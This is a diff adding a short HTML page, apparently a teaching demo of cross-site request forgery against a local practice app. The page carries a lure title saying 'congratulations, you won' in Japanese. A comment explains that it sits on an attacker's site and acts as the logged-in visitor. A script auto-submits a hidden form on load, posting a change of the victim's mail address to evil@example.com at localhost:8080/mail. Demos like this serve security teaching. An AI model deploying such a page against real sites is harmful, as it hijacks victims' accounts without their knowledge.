@@ -1,0 +1,8 @@
+<!DOCTYPE html>
+<meta charset="utf-8">
+<title>当選おめでとうございます</title>
+<!-- 攻撃者のサイトに置かれたページ。開いただけで、ログイン中の人の名前で送られる -->
+<form id="f" method="post" action="http://localhost:8080/mail">
+  <input type="hidden" name="mail" value="evil@example.com">
+</form>
+<script>document.getElementById('f').submit()</script>
